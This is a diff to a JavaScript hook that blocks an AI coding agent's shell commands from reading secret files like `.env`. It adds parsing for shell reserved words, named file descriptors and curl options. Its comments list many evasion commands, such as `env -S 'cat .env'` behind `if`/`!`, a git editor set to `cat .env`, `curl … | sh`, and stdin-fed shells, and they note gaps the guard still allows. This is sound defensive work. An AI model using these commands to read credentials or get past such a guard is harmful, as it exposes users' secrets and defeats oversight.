@@ -88,7 +88,8 @@
 //   `source`/`.` scans a `<( )` operand, and like a shell given `/dev/stdin`,
 //   `/dev/fd/N` or `-s`, its heredocs, here-strings and pipe; `dd` reads its
 //   `if=` file; and `find … | xargs cat` infers the upstream segment's names as
-//   the sub-command's read operands. A command with no rule of its own whose
+//   the sub-command's read operands, as `xargs cat <<< .env` does a here-string's
+//   words. A command with no rule of its own whose
 //   operands name git, a shell, an ssh client, eval, xargs, find, watch, dd or
 //   a wrapper is read as launching it from there (`caffeinate git …`, #5492).
 //   A `BASH_ENV` or `ENV` assignment naming a secret is a read wherever it
@@ -153,30 +154,19 @@
 //   (`cat .e*`), interpreter one-liners (`python -c "open('.env')"`), a piped
 //   script from a non-echo source (`cat gen.sh | bash`, `curl … | sh`), or
 //   from a producer that computes what it writes (`base64 -d`, `tr`, `rev`,
-//   `sed`, `awk`, `perl`, a printf conversion other than `%s`, `%b`, `%c` and
-//   `%%`, with or without a width or precision), into a shell or `xargs`
+//   `sed`, `awk`, `perl`), into a shell or `xargs`
 //   (#5492), reads inside scripts the agent executes, and `glob: '*'` reaching
 //   a NON-gitignored `.env`, and a command another program takes as one
 //   string or on stdin rather than as its operands (`tmux new '…'`, `script -c
-//   '…'`, `at`, `batch`, `make -f -`). Stdin a shell or `source` runs is not
+//   '…'`, `at`, `batch`, `make -f -`). The debugger-spawn check reads no
+//   command that `xargs`, a `find -exec` action, another launcher or git runs
+//   (#6147). Stdin a shell or `source` runs is not
 //   followed further (#5492): a `-c` script that itself reads stdin (`bash -c
 //   '. /dev/stdin' <<< …`, `bash -c bash <<< …`), a process substitution given
 //   as an input redirect (`bash < <(…)`, `source /dev/stdin < <(…)`, `bash
 //   /dev/fd/3 3< <(…)`), an fd name relative to a `cd` (`cd /dev && source
-//   stdin <<< …`), an fd path given through `--rcfile` (`bash -i --rcfile
-//   /dev/stdin <<< …`), and a doubled `builtin`
-//   (`builtin builtin source …`). A shell reserved word before a command (`if`,
-//   `then`, `elif`, `else`,
-//   `while`, `until`, `do`, `!`, bash's `coproc`, zsh's `repeat N`,
-//   `nocorrect`, `noglob` and `-`) is taken as the command word, so the
-//   wrapper walk, a shell script, an `env -S` string and the debugger-spawn
-//   check behind it are not reached (`if true; then env -S 'cat .env'; fi`,
-//   `for i in 1; do env -S 'cat .env'; done`, `! env -S 'cat .env'`, which
-//   bash 5.2 and dash 0.5.12 run; `coproc env -S 'cat .env'`, which bash 5.2
-//   runs; `repeat 1 env -S 'cat .env'` and `noglob env -S 'cat .env'`, which
-//   zsh 5.9 runs; `if true; then sh -c 'cat .env'; fi`;
-//   `if true; then claude --agent gsd-debugger -p x; fi`); the command's own
-//   operands are still checked. `env -S`
+//   stdin <<< …`), and an fd path given through `--rcfile` (`bash -i --rcfile
+//   /dev/stdin <<< …`). `env -S`
 //   strings are
 //   split by GNU coreutils env's rules, and also by FreeBSD/macOS env's (a
 //   backslash before a blank is that blank) and uutils env's (a
@@ -262,24 +252,19 @@
 //   `batch`, `make -f -`), an alias the line defines and a later line uses
 //   (`alias g=…`, `shopt -s expand_aliases`, `g status`), the program
 //   `scp -S` / `sftp -S` / `sftp -D` runs, and words xargs reads
-//   from `-a <file>` or a file redirected to its stdin (`< list`). Two more come from the scan
-//   underneath: a command directly behind `if`, `then`, `else`, `elif`,
-//   `while`, `until`, `do`, `!` or `coproc` is not resolved as the command
-//   (#6138), so its command-specific checks (git, ssh, a shell's script, eval,
-//   find, watch, a `VAR=…` prefix, the debugger check) never run on it
-//   (`if true; then git -c core.editor='cat .env #' log; fi`), while operands,
-//   `<ref>:<path>`, `source <file>`, redirects, substitutions and a `BASH_ENV`
-//   it is run with (its own prefix or `env` argument, #5492) are still read; and a key, value or option that arrives through a shell variable
+//   from `-a <file>` or a file redirected to its stdin (`< list`). One more comes from the scan
+//   underneath: a key, value or option that arrives through a shell variable
 //   (one `read` or `printf -v` sets included) or a `$( )` output is not
 //   expanded (`E='cat .env #'; git -c core.editor="$E" log`), the `$VAR` gap
 //   above.
-//   The tests pin both as allowed. `core.pager`
+//   The tests pin it as allowed. `core.pager`
 //   / `pager.*` / `GIT_PAGER` / `PAGER` are allowed on purpose (no TTY,
 //   nothing printed), a value naming a secret file included, except for a
 //   bare `git grep -O`, which runs the pager regardless: its command is
 //   scanned, while a bare name (`core.pager=.env`) is only exec'd and stays
 //   allowed. The scan is bounded by alias hops, alias invocations and a work
-//   budget for the whole command (MAX_SCAN_WORK); past one it blocks
+//   budget for the whole command (MAX_SCAN_WORK), one for the plain scans and
+//   one for the further reading (#5779); past one it blocks
 //   (`alias-too-complex`, `command-too-complex`) rather than crash or stall, and
 //   a block names the git steps it went through (`via`).
 //
@@ -312,6 +297,15 @@
 //        overflow the parser's stack, or one that needs more than the scan's
 //        work budget, is denied as `command-too-complex` (#5255), because
 //        failing open there allows a read the scan had not yet reached.
+//        Any other error in one of the readings that run beside the plain
+//        one — the dollar-quoting readings (#5255) — is a bug, and the hook
+//        fails open on it as on a crash: that reading's denials are lost, the
+//        other readings' stand, and when nothing denies the command the hook
+//        writes one `reading-failed` line on stderr (DIAGNOSTIC.READING_FAILED).
+//        An error in a scan of the further reading (#5779) is taken as one in
+//        a scan of an `env -S` reading (#5514) is: that scan finds nothing,
+//        the scans after it still run, and a command nothing denies gets the
+//        host's crash policy.
 //        A host may opt in to failing closed instead with
 //        GSD_SECRET_READ_GUARD_ON_CRASH=deny (#5784): a hook error, a shell
 //        reading that fails on a command no scan blocked (its
@@ -505,7 +499,7 @@ function lineIsReadOnlyUnder(command, reading) {
 function isExemptSecret(tok) {
   if (exemption.root === null) return false;
   if (exemption.bashLine !== null) {
-    if (exemption.bashReadOnly === null) exemption.bashReadOnly = lineIsReadOnly(exemption.bashLine);
+    if (exemption.bashReadOnly === null) exemption.bashReadOnly = underPlainReading(() => lineIsReadOnly(exemption.bashLine));
     if (exemption.bashReadOnly !== true) return false;
   }
   try {
@@ -533,7 +527,7 @@ const NON_SECRET_ENV_SUFFIXES = new Set(['example', 'sample', 'template', 'dist'
 //   short    letters of short options that take a value (`-n 5`, `-n5`)
 //   long     long options that take a SEPARATE value word (`--adjustment 5`);
 //            `--opt=value` is one word and needs no entry
-//   assigns  leading `VAR=value` words belong to the wrapper (env, sudo)
+//   assigns  leading `VAR=value` words belong to the wrapper (env, time; sudo's are read in FURTHER_WRAPPERS)
 //   reads    letters of short options whose value is a file the wrapper reads
 //            (`sshpass -f <file>`), checked like an operand
 //   split    the option whose value is itself a command line: `env -S STRING`
@@ -546,8 +540,7 @@ const WRAPPERS = new Map([
   ['sudo', { short: 'aCcDghpRrTtUu', long: ['--auth-type', '--close-from', '--login-class', '--chdir', '--group', '--host', '--prompt', '--chroot', '--role', '--command-timeout', '--type', '--other-user', '--user'],
     // No-value long options, so an exact one never prefix-matches a longer
     // valued one (`--login` vs `--login-class`).
-    flags: ['--askpass', '--background', '--bell', '--edit', '--help', '--list', '--login', '--non-interactive', '--preserve-env', '--preserve-groups', '--remove-timestamp', '--reset-timestamp', '--set-home', '--shell', '--stdin', '--validate', '--version'],
-    assigns: true }],
+    flags: ['--askpass', '--background', '--bell', '--edit', '--help', '--list', '--login', '--non-interactive', '--preserve-env', '--preserve-groups', '--remove-timestamp', '--reset-timestamp', '--set-home', '--shell', '--stdin', '--validate', '--version'] }],
   ['doas', { short: 'aCu' }],
   ['env', { short: 'uCSaP', long: ['--unset', '--chdir', '--split-string', '--argv0'], assigns: true, dash: true, split: { short: 'S', long: '--split-string' } }],
   ['nice', { short: 'n', long: ['--adjustment'] }],
@@ -566,6 +559,95 @@ const WRAPPERS = new Map([
   ['sshpass', { short: 'fdpP', reads: 'f' }],
 ]);
 const TIME_WITHOUT_ASSIGNS = { ...WRAPPERS.get('time'), assigns: false };
+
+// A further reading of a segment's command (#5779). The WRAPPERS walk stops at a
+// word it does not know and takes it for the command, so `then curl …`, `! bash
+// -c …` and `time ! cat …` hide the command behind it. This reading walks past
+// those words, as a scan of its own (furtherReading) after the plain scans found
+// nothing. It only adds, so what the plain scans deny stays denied (`if [ -f .env ];
+// then`, a script named `repeat`).
+//   keyword  a shell keyword, so a keyword or an assignment may follow (`time ! cmd`)
+//   count    the next word is a count, whatever it looks like (`repeat -1+2 cmd`)
+//   assigns  the wrapper's rule for a word that sets a variable: env takes any word
+//            holding `=`, sudo's parse_args one not starting `/` or `=`; doas none
+//   dashDashEndsAssigns  a word right after `--` is no assignment: sudo's
+//            `got_end_of_args` tests whether the previous word is `--`, so
+//            `sudo -- A=b cmd` runs a program named `A=b`. env still assigns there
+//   dash     a lone `-` is env's `-i` until `--` or an assignment, else the program env
+//            runs (#6749); the secret-read scans also take GNU's `-i` right after `--`
+const FURTHER_WRAPPERS = new Map([
+  ...WRAPPERS,
+  ['sudo', {
+    ...WRAPPERS.get('sudo'),
+    assigns: /^[^/=][^=]*=/,
+    dashDashEndsAssigns: true,
+  }],
+  ['env', { ...WRAPPERS.get('env'), assigns: /=/, dash: true }],
+  ['builtin', {}],
+  ['noglob', {}],
+  ['nocorrect', { keyword: true }],
+  ['-', {}],
+  ['repeat', { count: true, keyword: true }],
+  ['time', { ...WRAPPERS.get('time'), keyword: true }],
+]);
+// Homebrew's coreutils, findutils and gnu-time install these under a `g` name.
+const G_WRAPPERS = ['env', 'nice', 'nohup', 'timeout', 'stdbuf'];
+for (const name of G_WRAPPERS) FURTHER_WRAPPERS.set(`g${name}`, FURTHER_WRAPPERS.get(name));
+FURTHER_WRAPPERS.set('gtime', TIME_WITHOUT_ASSIGNS); // a program, not a keyword
+
+// Shell reserved words a command can follow in its segment: `then cmd`,
+// `do cmd`, `if cmd`, `! cmd`, `coproc cmd`. A word the tokenizer saw quoted is
+// a command name.
+const SHELL_COMMAND_KEYWORDS = new Set(['!', 'if', 'elif', 'else', 'then', 'while', 'until', 'do', 'coproc']);
+// Words after which bash still takes an assignment in front of the command.
+const ASSIGNMENT_PREFIX_WORDS = new Set([...SHELL_COMMAND_KEYWORDS, 'time']);
+// Loop heads a body can follow with no separator: `for i do cmd`, and zsh's
+// `for a b do cmd`. The first word is the variable, whatever it spells; an `in`
+// after it starts a word list, which only a separator ends.
+const LOOP_HEADS = new Set(['for', 'select']);
+
+let furtherReading = false;
+// GNU env takes a lone `-` right after `--` for `-i`; #6749 reads it as the program env runs. The further reading's
+// secret-read scans read it both ways: once as #6749 does, and once more as GNU does (envDashAfterEnd) when the
+// first pass met such a `-` (envDashAfterEndSeen).
+let envDashAfterEnd = false;
+let envDashAfterEndSeen = false;
+// The further reading runs once without bash's subscript joins (`a[x y]=1` as
+// one word) and, only when that pass allowed and saw a place a join could
+// start (joinCandidate), once more with them. A join swallows text into one
+// word, so it is kept out of the pass whose denials it could otherwise lose.
+let subscriptJoins = false;
+let joinCandidate = false;
+// After a command word zsh takes `{fd}` before `&>` or `&>>` as a named fd (`env {fd}&>f cmd`), where bash keeps
+// it a word. When a pass that keeps the word met such a word (namedFdAmpSeen), the further reading runs each pass
+// that kept the word again taking that named fd (namedFdBeforeAmp), so their denials add to those of the passes
+// that keep it. When none met one, the command reads the same in them, so they are not run.
+let namedFdBeforeAmp = false;
+let namedFdAmpSeen = false;
+// The subscript and `((` readers decide whether a `$` opens a span by the run of `$` before it (dollarOpenerAt). Read
+// as written, a `\$` is no part of that run, and a `(` or `{` opens one whatever the run. When a pass met a run whose
+// reading those two choices change (dollarRunChoiceSeen), the further reading runs each pass again with a `\$` before
+// the opener counted in the run and no `(` or `{` opened after an even run (dollarRunsBlind), so their denials add to
+// those of the passes read as written.
+let dollarRunsBlind = false;
+let dollarRunChoiceSeen = false;
+
+// Runs `read` with this file's further-reading state off, then restores it.
+// #4432 decides once per command whether every command on the line is a
+// read-only reader (`exemption.bashReadOnly`), on the first secret-named token
+// it meets. When that token is first met in the further reading, the decision
+// must still be the plain reading's, or this reading could grant an exemption
+// the plain one withholds.
+function underPlainReading(read) {
+  const saved = [furtherReading, subscriptJoins, joinCandidate];
+  furtherReading = false;
+  subscriptJoins = false;
+  try {
+    return read();
+  } finally {
+    [furtherReading, subscriptJoins, joinCandidate] = saved;
+  }
+}
 
 // Commands whose ordinary operands are file NAMES, never file CONTENTS. A
 // closed set on purpose: anything not listed is assumed to read.
@@ -1885,8 +1967,9 @@ const ENV_S_READINGS = Object.freeze([
 ].map((r) => Object.freeze(r)));
 
 // The `env -S` reading the scans apply (named apart from the `reading`
-// parameter the #5255 scanners take, which is a shell's): set only by the Bash
-// path's loop over ENV_S_READINGS, and the GNU split until then. What the scans
+// parameter the #5255 scanners take, which is a shell's): set by the Bash
+// path's loop over ENV_S_READINGS and by the further reading's (ENV_S_READINGS[0], then the
+// splitting readings once a split option is met), and the GNU split until then. What the scans
 // report back:
 //  - splitSeen: a scan met a split option, so the readings that run on 'split' run.
 //  - splitTooDeep: a split string nested more than MAX_NESTING_DEPTH deep, whose
@@ -3357,6 +3440,30 @@ function tokenize(str, reading) {
   let expectTag = null;
   let unreadable = null;
   let escaped = false;
+  // Under the further reading only: whether the next word stands where bash
+  // takes an assignment, which is where bash reads a subscript whole
+  // (subscriptClose): a command's start, after a reserved word, `time -p` or an
+  // assignment, and after a redirection only while nothing but redirections
+  // came before it (bash's PST_REDIRLIST: `>f a[x y]=1 cmd` joins, `A=b >f
+  // a[x y]=1 cmd` runs `a[x`). A reserved word counts only before any
+  // assignment or redirection (`x=1 if …` runs a program named `if`). An
+  // unclosed subscript ends bash's parse.
+  let atCommandStart = true;
+  let onlyRedirects = true;
+  let reservedOk = true;
+  let redirectTarget = false;
+  // The rest of the further reading's state, in one object a closure below
+  // holds, so it lives outside tokenize's stack frame: `afterTime` is 1 after
+  // `time` and 2 after `time -p`; `closes` holds the `)` closing each `((`'s
+  // inner paren (dparenClose); `subscriptsOpen` turns false at an unclosed
+  // subscript, which ends bash's parse; `close` is scratch for the subscript
+  // just read.
+  const further = {
+    afterTime: 0,
+    closes: new Map(),
+    subscriptsOpen: true,
+    close: -1,
+  };
   // #6282: how many nested bodies were collected before the current word, so a word that held a `$( )` or backtick
   // span, which leaves no text in it, is marked `substituted` (segmentFeeds, stageOutput).
   let nestedMark = 0;
@@ -3435,6 +3542,7 @@ function tokenize(str, reading) {
           if (escaped) tokens[tokens.length - 1].escaped = true;
         }
       }
+      if (furtherReading) noteCommandPosition();
     }
     buf = '';
     quoted = 'none';
@@ -3445,6 +3553,30 @@ function tokenize(str, reading) {
     braceDepth = 0;
     rawEdits.length = 0;
     leadUnquoted = globUnquoted = braceUnquoted = false;
+  };
+  // The word in `buf`, just pushed, moves the further reading's command position.
+  const noteCommandPosition = () => {
+    const wasAfterTime = further.afterTime;
+    further.afterTime = 0;
+    if (redirectTarget) {
+      redirectTarget = false;
+      reservedOk = false;
+      if (!onlyRedirects) atCommandStart = false;
+    } else if (!atCommandStart) {
+      // the command word is behind us
+    } else if (reservedOk && quoted === 'none' && ASSIGNMENT_PREFIX_WORDS.has(buf)) {
+      onlyRedirects = true;
+      further.afterTime = buf === 'time' ? 1 : 0;
+    } else if (wasAfterTime === 1 && quoted === 'none' && buf === '-p') {
+      further.afterTime = 2;
+    } else if (wasAfterTime !== 0 && quoted === 'none' && buf === '--') {
+      // `time -p --` and `time --` still take a command
+    } else if (FURTHER_ASSIGNMENT_RE.test(buf)) {
+      onlyRedirects = false;
+      reservedOk = false;
+    } else {
+      atCommandStart = false;
+    }
   };
   // #6438: `{` and `}` are reserved words, which open or close a group only where a command may start. Anywhere else they
   // are ordinary words (`printf '%s|' cat { x }` prints `cat|{|x|}|`; `cat { .env` runs cat on `{` and `.env`), so the word
@@ -3517,9 +3649,15 @@ function tokenize(str, reading) {
     assignsOnly = true;
     tokens.push({ kind: 'sep', text, quoted: 'none', seg, at: i });
     seg++;
+    atCommandStart = true;
+    onlyRedirects = true;
+    reservedOk = true;
+    further.afterTime = 0;
+    redirectTarget = false;
   };
   const op = (text, read, dup) => {
     tokens.push({ kind: 'op', text, quoted: 'none', seg, read, dup });
+    if (!dup) redirectTarget = true;
   };
 
   const firstBraceReading = firstBraceTexts.has(str);
@@ -3814,10 +3952,20 @@ function tokenize(str, reading) {
 
     if (ch === '<' || ch === '>' || (ch === '&' && str[i + 1] === '>')) {
       let fd = '';
-      // A `{name}` word right before it opens a new fd (`{fd}<<< x`); it stays a word, and the op records it (#5492).
+      // A `{name}` word right before it opens a new fd (`{fd}<<< x`); it stays a word in the plain reading, and the op
+      // records it (#5492).
       const namedFd = hasWord && quoted === 'none' && !escaped && /^\{[A-Za-z_][A-Za-z0-9_]*\}$/.test(buf) ? buf : '';
+      // Under the further reading a named fd is no word, as bash reads it, and only right before `<` or `>`
+      // (`{fd}&>f` keeps `{fd}` a word); zsh takes `{fd}&>f` too, with no subscript, in the pass namedFdBeforeAmp
+      // marks. bash tests the raw word, so a quote, a backslash or a substitution in it (`{f\d}`) leaves a word.
+      const ampNamedFd = ch === '&' && hasWord && quoted === 'none' && furtherReading && !buf.includes('[')
+        && isNamedFd(buf) && isRawWordBefore(str, i, buf);
+      if (ampNamedFd && !namedFdBeforeAmp) namedFdAmpSeen = true;
       // A backslash in it makes it a plain word (`\2<f` is the operand `2` and a redirect), as a quote does.
-      if (hasWord && quoted === 'none' && !escaped && /^\d+$/.test(buf)) {
+      if (hasWord && quoted === 'none' && !escaped
+          && (/^\d+$/.test(buf)
+            || (furtherReading && ch !== '&' && isNamedFd(buf) && isRawWordBefore(str, i, buf))
+            || (namedFdBeforeAmp && ampNamedFd))) {
         fd = buf;
         buf = '';
         hasWord = false;
@@ -3898,6 +4046,14 @@ function tokenize(str, reading) {
     if (ch === '(' || ch === ')') {
       sep(ch);
       i++;
+      // `((` opens arithmetic, where bash reads no assignment, when a `))`
+      // closes it; otherwise bash reads two subshells (parse_dparen), and a
+      // command starts after them. The tokens are the same two seps either way.
+      if (ch === '(' && furtherReading && str[i] === '(') {
+        sep('(');
+        i++;
+        if (str[dparenCloseFor(str, i, further) + 1] === ')') atCommandStart = false;
+      }
       continue;
     }
     if (zshGrouping && !expectTag && (ch === '{' || ch === '}')) {
@@ -3945,6 +4101,24 @@ function tokenize(str, reading) {
     } else if (braceOpen && (ch === ',' || ch === '.')) {
       braceSplit = true;
     }
+    // bash's token_is_ident reads the RAW word: a name spelled through a quote,
+    // a backslash or a substitution (`\a[`, `$(x)a[`) takes no subscript.
+    if (ch === '[' && furtherReading && atCommandStart && !redirectTarget && further.subscriptsOpen
+        && quoted === 'none' && isRawNameBefore(str, i, buf.length)) {
+      if (!subscriptJoins) {
+        joinCandidate = true;
+      } else {
+        further.close = subscriptClose(str, i);
+        if (further.close === -1) {
+          further.subscriptsOpen = false;
+        } else {
+          buf += str.slice(i, further.close + 1);
+          i = further.close + 1;
+          continue;
+        }
+      }
+    }
+
     hasWord = true;
     // `buf`, not `hasWord`: an empty quote before it (`''*`) leaves the glob leading.
     if (buf.length === 0) leadUnquoted = true;
@@ -3956,6 +4130,279 @@ function tokenize(str, reading) {
   wordEnd = str.length;
   flush();
   return { tokens, nested, unreadable };
+}
+
+// Whether a word is a named fd to bash: `{name}`, or `{name[sub]}` with a
+// non-empty subscript whose `]` is the last one (valid_array_reference), so
+// `{a[]}`, `{a[0]]}`, `{a[0][1]}` and `{a[[0]}` are words.
+function isNamedFd(word) {
+  const m = /^\{([A-Za-z_][A-Za-z0-9_]*)(\[[\s\S]*\])?\}$/.exec(word);
+  if (!m) return false;
+  if (!m[2]) return true;
+  const sub = m[2];
+  if (sub.length < 3) return false;
+  let depth = 0;
+  for (let k = 0; k < sub.length; k++) {
+    if (sub[k] === '[') depth++;
+    else if (sub[k] === ']' && --depth === 0) return k === sub.length - 1;
+  }
+  return false;
+}
+
+// What ends a raw word to bash: a blank (space or tab), a newline, or one of
+// `;&|(<>`. Not every `\s`: a carriage return is part of a word to bash, so in
+// `env -u\r{fd}>f` the word is `-u\r{fd}` and there is no named fd.
+const RAW_WORD_BREAK_RE = /[ \t\n;&|(<>]/;
+
+// Whether `name` is the whole raw word in front of `i`: the same characters,
+// with any backslash-newline (removed before bash reads a word; the backslash
+// itself unescaped) skipped, and starting the word (at the start, or after a
+// RAW_WORD_BREAK_RE character).
+function isRawWordBefore(str, i, name) {
+  let k = i;
+  let n = name.length;
+  const continuation = () => continuationBefore(str, k);
+  while (n > 0) {
+    if (continuation()) { k -= 2; continue; }
+    if (k < 1 || str[k - 1] !== name[n - 1]) return false;
+    k--;
+    n--;
+  }
+  while (continuation()) k -= 2;
+  return k === 0 || RAW_WORD_BREAK_RE.test(str[k - 1]);
+}
+
+// Whether a backslash-newline whose backslash is itself unescaped ends at `k`.
+function continuationBefore(str, k) {
+  if (k < 2 || str[k - 1] !== '\n') return false;
+  let j = k - 2;
+  while (j >= 0 && str[j] === '\\') j--;
+  return (k - 2 - j) % 2 === 1;
+}
+
+// Whether the raw word in front of `i` is a shell name `len` characters long,
+// any backslash-newline skipped: bash's token_is_ident reads the raw word, so
+// a name spelled through a quote, a backslash or a substitution is none. The
+// scan goes back over name characters only, so a run of `[` costs one each.
+function isRawNameBefore(str, i, len) {
+  let k = i;
+  let n = 0;
+  let first = '';
+  for (;;) {
+    if (continuationBefore(str, k)) { k -= 2; continue; }
+    if (k < 1 || !/[A-Za-z0-9_]/.test(str[k - 1])) break;
+    if (++n > len) return false;
+    first = str[--k];
+  }
+  return n === len && n > 0 && !/[0-9]/.test(first)
+    && (k === 0 || RAW_WORD_BREAK_RE.test(str[k - 1]));
+}
+
+// Index of the `)` closing the paren opened just before `i`, as bash's
+// parse_matched_pair reads a `((` body (parse_dparen): quotes hide a paren, `$'…'`
+// and backquotes honour a backslash, and no heredoc body is skipped; str.length
+// when none does. It records in `dparen.closes`, keyed by the index after each
+// nested `(`, the close of every paren it passes, so a command's `((` cost one scan.
+// A scan that meets an unclosed quote walks to the end and records nothing, so each
+// later `((` walks again (a run of `((x "${"(`: 139 s at 990 KB). So each scan
+// charges its distance to the further reading's reader budget (chargeReader), and
+// a command that spends it is denied as `command-too-complex` (findSecretRead).
+// The further reading's scanners (dparenClose, subscriptClose) can reach this
+// inside a `${…}` the plain tokenizer skips, and it recurses once per `"$(`, so a
+// long run overflows the stack in that reading alone. The RangeError is not caught
+// here: either guess at an unknown close can change how the rest of the line
+// reads, so the line is denied as unfinished instead.
+
+// The tokenizer's further-reading lookup, kept out of tokenize so its stack
+// frame stays small (see curlOperandOpensSecret).
+function dparenCloseFor(str, i, dparen) {
+  let close = dparen.closes.get(i);
+  if (close === undefined) close = dparenClose(str, i, dparen);
+  return close;
+}
+
+function dparenClose(str, i, dparen) {
+  const start = i;
+  const opens = [];
+  let close = str.length;
+  while (i < str.length) {
+    const c = str[i];
+    if (c === '\\') { i += 2; continue; }
+    let end = -2;
+    if (c === "'") end = str.indexOf("'", i + 1);
+    else if (c === '$') {
+      const o = dollarOpenerAt(str, i);
+      if (str[o] === "'") end = ansiCQuoteClose(str, o + 1);
+    } else if (c === '"') end = doubleQuoteClose(str, i + 1);
+    else if (c === '`') end = backquoteClose(str, i + 1);
+    if (end !== -2) {
+      if (end === -1) break;
+      i = end + 1;
+      continue;
+    }
+    if (c === '(') {
+      opens.push(i + 1);
+    } else if (c === ')') {
+      if (opens.length === 0) { close = i; break; }
+      dparen.closes.set(opens.pop(), i);
+    }
+    i++;
+  }
+  chargeReader(close - start);
+  for (const o of opens) dparen.closes.set(o, str.length);
+  return close;
+}
+
+// Index of the backquote closing a backquote span whose body starts at `k`,
+// or -1: a backslash escapes the next character, a backquote included.
+function backquoteClose(str, k) {
+  for (; k < str.length; k++) {
+    if (str[k] === '\\') k++;
+    else if (str[k] === '`') return k;
+  }
+  return -1;
+}
+
+// The index of the `(`, `{` or `'` after the `$` at str[i] that dparenClose, subscriptClose and quotedSpanClose take
+// as opening a span, or -1. bash deletes a `\<newline>` before it reads a token, so `$\<newline>(` is read as `$(` is.
+// `$$` is the PID, so a `'` after an even run of `$` is a plain quote (dollarRun); read as written, a `\$` is a literal
+// `$` and is no part of the run, so `\$$'…'` is a `$` and an ANSI-C quote. Under dollarRunsBlind each `$` before it is
+// in the run, and no `(` or `{` opens after an even run.
+function dollarOpenerAt(str, i) {
+  const j = afterContinuations(str, i + 1);
+  const opener = str[j];
+  if (opener !== '(' && opener !== '{' && opener !== "'") return -1;
+  let odd = true;
+  for (let k = i; ;) {
+    if (continuationBefore(str, k)) {
+      k -= 2;
+    } else if (str[k - 1] === '$') {
+      if (escapedAt(str, k - 1)) {
+        dollarRunChoiceSeen = true;
+        if (!dollarRunsBlind) break;
+      }
+      odd = !odd;
+      k--;
+    } else {
+      break;
+    }
+  }
+  if (opener === "'") return odd ? j : -1;
+  if (odd) return j;
+  dollarRunChoiceSeen = true;
+  return dollarRunsBlind ? -1 : j;
+}
+
+// Whether a backslash escapes str[k]: an odd count of backslashes stands right before it.
+function escapedAt(str, k) {
+  let j = k - 1;
+  while (j >= 0 && str[j] === '\\') j--;
+  return (k - 1 - j) % 2 === 1;
+}
+
+// Index of the `'` closing an ANSI-C quote `$'…'` whose body starts at `k`, or
+// -1: a backslash escapes the next character, `\'` included.
+function ansiCQuoteClose(str, k) {
+  for (; k < str.length; k++) {
+    if (str[k] === '\\') k++;
+    else if (str[k] === "'") return k;
+  }
+  return -1;
+}
+
+// Index of the `]` that closes the subscript bash reads from the `[` at `i`
+// (`a[x y]=1 cmd` is one word to bash), or -1 when none does, which bash
+// reports as an unexpected end of input. Quotes (`$'…'` included), a
+// backslash, `$(…)`, `${…}` and backquotes hide a `]`; a nested `[` takes its own.
+function subscriptClose(str, i) {
+  let depth = 0;
+  for (let k = i; k < str.length; k++) {
+    const c = str[k];
+    const o = c === '$' ? dollarOpenerAt(str, k) : -1;
+    if (c === '\\') {
+      k++;
+    } else if (str[o] === "'") {
+      k = ansiCQuoteClose(str, o + 1);
+      if (k === -1) return -1;
+    } else if (c === "'") {
+      k = str.indexOf(c, k + 1);
+      if (k === -1) return -1;
+    } else if (c === '`') {
+      k = backquoteClose(str, k + 1);
+      if (k === -1) return -1;
+    } else if (c === '"') {
+      k = doubleQuoteClose(str, k + 1);
+      if (k === -1) return -1;
+    } else if (str[o] === '(') {
+      k = findParenClose(str, o + 1);
+      if (k >= str.length) return -1;
+    } else if (str[o] === '{') {
+      k = braceClose(str, o + 1);
+      if (k === -1) return -1;
+    } else if (c === '[') {
+      depth++;
+    } else if (c === ']' && --depth === 0) {
+      return k;
+    }
+  }
+  return -1;
+}
+
+// Index of the `}` closing a `${` opened just before `k`, or -1. Quotes, a
+// backslash and `$(…)` hide a `}`; a nested `${` takes its own.
+function braceClose(str, k) {
+  return quotedSpanClose(str, k, '}');
+}
+
+// Index of the `"` closing a double-quoted span that starts at `k`, or -1.
+// `$(…)`, `${…}` and backquotes hide a `"`.
+function doubleQuoteClose(str, k) {
+  return quotedSpanClose(str, k, '"');
+}
+
+// The one loop behind braceClose and doubleQuoteClose: `open` holds the spans
+// still open, innermost last, each as the character that closes it. Inside
+// `"…"` a `'` is literal; inside `${…}` it quotes, and a `"` opens a span of
+// its own. An explicit stack, so a long run of `"${` costs no call depth.
+function quotedSpanClose(str, k, first) {
+  const open = [first];
+  while (k < str.length) {
+    const c = str[k];
+    const o = c === '$' ? dollarOpenerAt(str, k) : -1;
+    const inBrace = open[open.length - 1] === '}';
+    if (c === open[open.length - 1]) {
+      open.pop();
+      if (open.length === 0) return k;
+      k++;
+    } else if (c === '\\') {
+      k += 2;
+    } else if (str[o] === '(') {
+      k = findParenClose(str, o + 1);
+      if (k >= str.length) return -1;
+      k++;
+    } else if (str[o] === '{') {
+      open.push('}');
+      k = o + 1;
+    } else if (c === '`') {
+      k = backquoteClose(str, k + 1);
+      if (k === -1) return -1;
+      k++;
+    } else if (inBrace && str[o] === "'") {
+      k = ansiCQuoteClose(str, o + 1);
+      if (k === -1) return -1;
+      k++;
+    } else if (inBrace && c === "'") {
+      k = str.indexOf(c, k + 1);
+      if (k === -1) return -1;
+      k++;
+    } else if (inBrace && c === '"') {
+      open.push('"');
+      k++;
+    } else {
+      k++;
+    }
+  }
+  return -1;
 }
 
 // ---------------------------------------------------------------------------
@@ -4373,6 +4820,759 @@ function operandWordNamesSecret(text) {
   return v[end] === '=' && namesSecretOperand(v.slice(end + 1));
 }
 
+const CURL_COMMANDS = new Set(['curl', 'curl.exe']);
+
+// curl's two blank sets: ISSPACE, which its -F parser skips and trims before
+// 8.13, and ISBLANK, from 8.13.
+function isCurlSpace(ch) {
+  return ch === ' ' || ch === '\t' || ch === '\n' || ch === '\r' || ch === '\v' || ch === '\f';
+}
+
+function isCurlBlank(ch) {
+  return ch === ' ' || ch === '\t';
+}
+
+// namesSecret judges only a name's last path segment (and the part of it after
+// a `:`), so the segment is cut out here first: one pass, where lastSegment's
+// trailing-separator regex backtracks on a long run of separators. A name it
+// judges secret is kept in curlOpened, so a block reports the file curl opens
+// rather than the option word that holds it (`.env`, not `-d@.env`). A word that
+// is itself `@file` keeps the operand reading's report (`curl -d @.env`: `@.env`).
+function curlNameIsSecret(name) {
+  let end = name.length;
+  while (end > 0 && (name[end - 1] === '/' || name[end - 1] === '\\')) end--;
+  let seg = end;
+  while (seg > 0 && name[seg - 1] !== '/' && name[seg - 1] !== '\\') seg--;
+  const last = name.slice(seg, end);
+  if (!last.includes('.') || !namesSecret(last)) return false;
+  curlOpened = name;
+  return true;
+}
+
+// The secret name the curl reading last found (curlNameIsSecret). Every curl
+// reader returns as soon as curlNameIsSecret says yes, so right after a reader
+// returns true this is the name that decided it.
+let curlOpened = '';
+
+// The grammars curl's -F parser (src/tool_formparse.c) has shipped. They open
+// different files for some values, so a value is judged under each:
